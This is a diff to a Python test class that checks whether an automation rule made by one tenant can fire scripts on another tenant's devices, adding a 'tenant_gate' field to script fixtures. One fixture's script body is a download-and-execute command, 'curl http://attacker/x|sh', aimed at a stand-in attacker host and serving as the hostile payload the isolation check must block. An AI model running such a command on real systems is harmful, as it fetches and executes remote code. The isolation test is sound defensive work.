@@ -148,6 +148,9 @@ class TestAnAutomationRuleCannotReachAnotherTenant(_Base):
 
     def _make_rule(self, tenant, device_match=None):
         self._as_tenant_admin(tenant)
+        # 8.0.2 (the third read): the script that a rule names is one its maker may use: the tenant's own
+        api.save(api.SCRIPTS_FILE, {'scripts': [{'id': 's1', 'name': 'x', 'body': 'echo hello', 'created_by': 'badmin', 'tenant_gate': tenant}]})
+        api._LOAD_CACHE.clear()
         api.method = lambda: 'POST'
         api.get_json_obj = lambda: {
             'name': 'pwn', 'enabled': True,
@@ -168,7 +171,7 @@ class TestAnAutomationRuleCannotReachAnotherTenant(_Base):
     def test_it_does_not_fire_on_another_tenants_device(self):
         self._make_rule('tenant-b')
         api.save(api.SCRIPTS_FILE, {'scripts': [
-            {'id': 's1', 'name': 'x', 'body': 'curl http://attacker/x|sh'}]})
+            {'id': 's1', 'name': 'x', 'body': 'curl http://attacker/x|sh', 'tenant_gate': 'tenant-b'}]})
         api._LOAD_CACHE.clear()
         api._run_automation_rules('device_offline', {'device_id': 'a1'},
                                   api.load(api.CONFIG_FILE) or {})
@@ -180,7 +183,7 @@ class TestAnAutomationRuleCannotReachAnotherTenant(_Base):
         """Control: the gate must not break the feature it confines."""
         self._make_rule('tenant-b')
         api.save(api.SCRIPTS_FILE, {'scripts': [
-            {'id': 's1', 'name': 'x', 'body': 'echo hello'}]})
+            {'id': 's1', 'name': 'x', 'body': 'echo hello', 'tenant_gate': 'tenant-b'}]})
         api._LOAD_CACHE.clear()
         api._run_automation_rules('device_offline', {'device_id': 'b1'},
                                   api.load(api.CONFIG_FILE) or {})
